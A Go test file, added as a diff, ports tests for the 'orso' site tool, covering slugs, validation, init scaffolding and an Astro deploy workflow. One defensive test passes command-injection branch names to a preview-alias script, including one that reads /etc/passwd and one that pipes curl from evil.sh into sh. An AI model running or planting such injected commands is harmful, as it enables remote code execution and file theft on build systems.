@@ -1,0 +1,303 @@
+package projects
+
+// Ports of the #[cfg(test)] units in src/projects/{mod,http,init}.rs and of
+// tests/projects/template_deploy.rs.
+
+import (
+	"os"
+	"os/exec"
+	"path/filepath"
+	"reflect"
+	"strings"
+	"testing"
+
+	"gopkg.in/yaml.v3"
+)
+
+func TestSlugifyCases(t *testing.T) {
+	for in, want := range map[string]string{"My Cool Site!": "my-cool-site", "  --a__b--  ": "a-b", "../../etc": "etc", "日本語": ""} {
+		if got := Slugify(in); got != want {
+			t.Errorf("Slugify(%q) = %q, want %q", in, got, want)
+		}
+	}
+	if len(Slugify(strings.Repeat("a", 200))) > maxSlugLen {
+		t.Fatal("slug too long")
+	}
+}
+
+func TestNameValidation(t *testing.T) {
+	if got := must(ValidateName("  Hi  ")); got != "Hi" {
+		t.Fatal(got)
+	}
+	for _, bad := range []string{"   ", "a\nb", strings.Repeat("x", MaxNameLen+1)} {
+		if _, err := ValidateName(bad); err == nil {
+			t.Errorf("%q accepted", bad)
+		}
+	}
+}
+
+func TestInstallRunsConfiguredCommand(t *testing.T) {
+	dir := t.TempDir()
+	os.WriteFile(filepath.Join(dir, "orso.json"), []byte(`{"install":"touch installed"}`), 0o644)
+	os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"name":"site"}`), 0o644)
+	if err := install(dir, fakeSettings{}, "", nil); err != nil {
+		t.Fatal(err)
+	}
+	if !isFile(filepath.Join(dir, "installed")) {
+		t.Fatal("install command did not run")
+	}
+	os.WriteFile(filepath.Join(dir, "orso.json"), []byte(`{"install":"exit 3"}`), 0o644)
+	if err := install(dir, fakeSettings{}, "", nil); err == nil || !strings.HasPrefix(err.Error(), "exit 3 failed") {
+		t.Fatal(err)
+	}
+}
+
+func TestIDValidity(t *testing.T) {
+	if !isValidID("my-site-2") {
+		t.Fatal("rejected a valid id")
+	}
+	for _, bad := range []string{"", "-x", ".orso", "a/b", "A", "a b", ".."} {
+		if isValidID(bad) {
+			t.Errorf("%q accepted", bad)
+		}
+	}
+}
+
+func TestConfirmFlagParsing(t *testing.T) {
+	if !hasConfirm("confirm=true") || !hasConfirm("a=b&confirm=true") {
+		t.Fatal("confirm not seen")
+	}
+	for _, bad := range []string{"", "confirm=false", "confirm", "confirm=truex", "xconfirm=true"} {
+		if hasConfirm(bad) {
+			t.Errorf("%q", bad)
+		}
+	}
+}
+
+// --- init.rs ---
+
+func TestInitWritesIntegrationSkillsAndOrsoJSON(t *testing.T) {
+	tmp := t.TempDir()
+	msg := must(Init(tmp, false, testAssets(t), fakeSettings{}))
+	if !isFile(filepath.Join(tmp, "integrations/orso/index.js")) || exists(filepath.Join(tmp, "integrations/orso/panel")) {
+		t.Fatal("integration not vendored")
+	}
+	for _, name := range BundledSkillNames {
+		for _, tree := range siteSkillTrees {
+			if !isFile(filepath.Join(tmp, tree, name, "SKILL.md")) {
+				t.Errorf("missing %s/%s", tree, name)
+			}
+		}
+	}
+	settings := string(must(os.ReadFile(filepath.Join(tmp, "orso.yml"))))
+	if !strings.HasPrefix(settings, YAMLSchemaComment) || exists(filepath.Join(tmp, "orso.json")) {
+		t.Fatal(settings)
+	}
+	if shipped := must(os.ReadFile(filepath.Join(tmp, SchemaPath))); string(shipped) != string(testAssets(t).Schema) {
+		t.Fatal("schema differs")
+	}
+	for _, want := range []string{DefaultInstall, "{port}", "{host}"} {
+		if !strings.Contains(settings, want) {
+			t.Errorf("settings lack %q", want)
+		}
+	}
+	for _, want := range []string{SchemaPath, "orso()", ".agents/skills/frontend-design/"} {
+		if !strings.Contains(msg, want) {
+			t.Errorf("message lacks %q", want)
+		}
+	}
+}
+
+func TestStarterSettingsIncludeContentPostsInBothFormats(t *testing.T) {
+	var y, j map[string]any
+	if err := yaml.Unmarshal([]byte(StarterSettings("orso.yml")), &y); err != nil {
+		t.Fatal(err)
+	}
+	if err := yaml.Unmarshal([]byte(StarterSettings("orso.json")), &j); err != nil {
+		t.Fatal(err)
+	}
+	if _, ok := y["$schema"]; ok {
+		t.Fatal("YAML points at the schema with a comment")
+	}
+	if j["$schema"] != SchemaRef {
+		t.Fatal(j["$schema"])
+	}
+	posts := y["content"].([]any)[0].(map[string]any)
+	if posts["name"] != "posts" || posts["preview"] != "/posts/{slug}/" ||
+		!reflect.DeepEqual(posts["view"].(map[string]any)["fields"], []any{"title", "date"}) {
+		t.Fatal(posts)
+	}
+	delete(j, "$schema")
+	if !reflect.DeepEqual(y, j) {
+		t.Fatalf("formats differ:\n%v\n%v", y, j)
+	}
+	if !strings.HasPrefix(StarterSettings("orso.json"), "{\n  \"$schema\"") {
+		t.Fatal("$schema must come first")
+	}
+}
+
+func TestInitWritesSkillsUnderOrsoJSONRoot(t *testing.T) {
+	tmp := t.TempDir()
+	site := filepath.Join(tmp, "site")
+	os.MkdirAll(site, 0o755)
+	os.WriteFile(filepath.Join(site, "astro.config.mjs"), []byte("export default {};\n"), 0o644)
+	os.WriteFile(filepath.Join(tmp, "orso.json"), []byte("{\n  \"root\": \"site\",\n  \"installDir\": \"site\"\n}\n"), 0o644)
+	keep := filepath.Join(site, ".agents/skills/seo")
+	os.MkdirAll(keep, 0o755)
+	os.WriteFile(filepath.Join(keep, "SKILL.md"), []byte("# keep\n"), 0o644)
+
+	msg := must(Init(tmp, false, testAssets(t), fakeSettings{}))
+	if !strings.Contains(msg, "kept existing") || !strings.Contains(msg, "site/.agents/skills/frontend-design/") {
+		t.Fatal(msg)
+	}
+	if !isFile(filepath.Join(site, "integrations/orso/index.js")) || exists(filepath.Join(tmp, "integrations/orso")) {
+		t.Fatal("integration in the wrong place")
+	}
+	for _, name := range BundledSkillNames {
+		if !isFile(filepath.Join(site, ".agents/skills", name, "SKILL.md")) {
+			t.Errorf("missing %s", name)
+		}
+	}
+	if string(must(os.ReadFile(filepath.Join(keep, "SKILL.md")))) != "# keep\n" {
+		t.Fatal("sibling skill touched")
+	}
+}
+
+func TestInitHonorsRootBeforeAstroConfigExists(t *testing.T) {
+	tmp := t.TempDir()
+	site := filepath.Join(tmp, "web")
+	os.MkdirAll(site, 0o755)
+	os.WriteFile(filepath.Join(tmp, "orso.json"), []byte(`{"root":"web"}`+"\n"), 0o644)
+	must(Init(tmp, false, testAssets(t), fakeSettings{}))
+	if !isFile(filepath.Join(site, "integrations/orso/index.js")) || !isFile(filepath.Join(site, ".agents/skills/frontend-design-saas/SKILL.md")) {
+		t.Fatal("not vendored under root")
+	}
+}
+
+func TestInitPreservesOrsoYmlWithoutForce(t *testing.T) {
+	tmp := t.TempDir()
+	must(Init(tmp, false, testAssets(t), fakeSettings{}))
+	custom := "# mine\ninstall: pnpm install\n"
+	os.WriteFile(filepath.Join(tmp, "orso.yml"), []byte(custom), 0o644)
+	stale := filepath.Join(tmp, "integrations/orso/stale-marker.js")
+	os.WriteFile(stale, []byte("// stale"), 0o644)
+	msg := must(Init(tmp, false, testAssets(t), fakeSettings{}))
+	if string(must(os.ReadFile(filepath.Join(tmp, "orso.yml")))) != custom || !strings.Contains(msg, "kept existing") {
+		t.Fatal(msg)
+	}
+	if exists(stale) || !isFile(filepath.Join(tmp, "integrations/orso/index.js")) {
+		t.Fatal("integration not refreshed")
+	}
+}
+
+func TestInitForceReplacesOrsoJSON(t *testing.T) {
+	tmp := t.TempDir()
+	os.WriteFile(filepath.Join(tmp, "orso.json"), []byte(`{"install":"x"}`+"\n"), 0o644)
+	must(Init(tmp, true, testAssets(t), fakeSettings{}))
+	settings := string(must(os.ReadFile(filepath.Join(tmp, "orso.json"))))
+	if !strings.Contains(settings, DefaultInstall) || strings.Contains(settings, `"x"`) {
+		t.Fatal(settings)
+	}
+	if exists(filepath.Join(tmp, "orso.yml")) {
+		t.Fatal("a project on orso.json keeps it")
+	}
+}
+
+func TestInitRejectsMissingDir(t *testing.T) {
+	_, err := Init(filepath.Join(t.TempDir(), "nope"), false, testAssets(t), fakeSettings{})
+	if err == nil || !strings.Contains(err.Error(), "nope") {
+		t.Fatal(err)
+	}
+}
+
+// --- tests/projects/template_deploy.rs ---
+
+const template = repoRoot + "/templates/astro-starter"
+
+func workflow(t *testing.T) string {
+	return string(must(os.ReadFile(filepath.Join(template, ".github/workflows/deploy.yml"))))
+}
+
+func previewAlias(t *testing.T, raw string) string {
+	t.Helper()
+	out, err := exec.Command("bash", filepath.Join(template, ".github/scripts/preview-alias.sh"), raw, "astro-starter").Output()
+	if err != nil {
+		t.Fatalf("preview-alias.sh %q: %v", raw, err)
+	}
+	return strings.TrimRight(string(out), "\n")
+}
+
+// assertValidAlias: a letter first, then [a-z0-9-], no trailing '-', and
+// <alias>-astro-starter within one 63-character DNS label.
+func assertValidAlias(t *testing.T, raw, alias string) {
+	t.Helper()
+	ok := alias != "" && alias[0] >= 'a' && alias[0] <= 'z' && !strings.HasSuffix(alias, "-") &&
+		len(alias)+1+len("astro-starter") <= 63
+	for _, c := range alias {
+		ok = ok && (c >= 'a' && c <= 'z' || c >= '0' && c <= '9' || c == '-')
+	}
+	if !ok {
+		t.Errorf("%q -> %q", raw, alias)
+	}
+}
+
+func TestPreviewAliasFollowsTheBranchName(t *testing.T) {
+	for raw, want := range map[string]string{"content/launch-week": "content-launch-week", "Fix_1.2": "fix-1-2", "123-start": "b-123-start"} {
+		if got := previewAlias(t, raw); got != want {
+			t.Errorf("%q -> %q, want %q", raw, got, want)
+		}
+	}
+}
+
+func TestLongBranchesAreCutToFitAndStayDistinct(t *testing.T) {
+	a := previewAlias(t, "content/"+strings.Repeat("x", 80)+"a")
+	b := previewAlias(t, "content/"+strings.Repeat("x", 80)+"b")
+	assertValidAlias(t, "long a", a)
+	assertValidAlias(t, "long b", b)
+	if a == b {
+		t.Fatal("aliases collide")
+	}
+}
+
+func TestPreviewAliasNeutralisesShellMetacharacters(t *testing.T) {
+	for _, evil := range []string{"x$(cat${IFS}/etc/passwd)", "x`id`", "a;curl${IFS}evil.sh|sh", "a\"b'c&&d", "", "---"} {
+		assertValidAlias(t, evil, previewAlias(t, evil))
+	}
+}
+
+func TestDeployCommandsUseTheSanitisedAliasNotTheRawHeadRef(t *testing.T) {
+	wf := workflow(t)
+	var commands []string
+	for _, l := range strings.Split(wf, "\n") {
+		if strings.HasPrefix(strings.TrimLeft(l, " \t"), "command:") {
+			commands = append(commands, l)
+		}
+	}
+	if len(commands) != 2 {
+		t.Fatal(commands)
+	}
+	preview, deploy := "", false
+	for _, c := range commands {
+		if strings.Contains(c, "head_ref") || strings.Contains(c, "ref_name") {
+			t.Error(c)
+		}
+		if strings.Contains(c, "versions upload") {
+			preview = c
+		}
+		deploy = deploy || strings.HasPrefix(strings.TrimLeft(c, " \t"), "command: deploy ")
+	}
+	if !strings.Contains(preview, `--preview-alias="${{ steps.alias.outputs.name }}"`) || !deploy {
+		t.Fatal(commands)
+	}
+	if !strings.Contains(wf, ".github/scripts/preview-alias.sh") || strings.Contains(wf, "pages deploy") {
+		t.Fatal("workflow")
+	}
+}
+
+func TestPRPreviewsCheckOutTheHeadSHATheyRecordTheDeploymentFor(t *testing.T) {
+	wf := workflow(t)
+	if !strings.Contains(wf, "ref: ${{ github.event.pull_request.head.sha || github.sha }}") ||
+		!strings.Contains(wf, "ref: context.payload.pull_request.head.sha") {
+		t.Fatal("checkout must build the PR head, not the merge commit")
+	}
+}
